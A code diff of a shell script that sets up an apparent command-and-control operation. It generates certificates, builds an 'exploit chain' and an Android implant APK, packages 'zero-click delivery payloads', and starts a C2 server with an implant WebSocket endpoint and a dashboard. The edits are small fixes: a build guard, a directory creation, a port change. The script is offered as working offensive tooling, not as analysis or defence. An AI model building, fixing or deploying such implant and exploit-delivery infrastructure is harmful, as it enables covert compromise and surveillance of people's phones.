@@ -12,7 +12,7 @@ echo "[*] Generating TLS certificates..."
 python3 c2_server.py --generate-exploit-chain
 
 # Generate the Android implant (requires Android SDK)
-if command -v gradle &> /dev/null; then
+if command -v gradle &> /dev/null && [ -d "android_implant" ]; then
     echo "[*] Building Android implant APK..."
     cd android_implant/
     gradle assembleRelease --quiet
@@ -36,6 +36,7 @@ print(f'[+] Chain payload: {len(chain)} bytes')
 
 # Package for delivery
 echo "[*] Preparing zero-click delivery payloads..."
+mkdir -p delivery
 python3 -c "
 from c2_server import ZeroClickDelivery
 import os
@@ -68,7 +69,7 @@ print('[+] Delivery payloads ready in ./delivery/')
 
 # Start C2
 echo "[*] Starting C2 server..."
-echo "[*] WSS Implant: wss://YOUR_SERVER:443/ws"
+echo "[*] WSS Implant: wss://YOUR_SERVER:8443/ws"
 echo "[*] Dashboard:   http://YOUR_SERVER:8080"
 echo "[*] Encryption key saved to implant_key.bin"
 echo ""
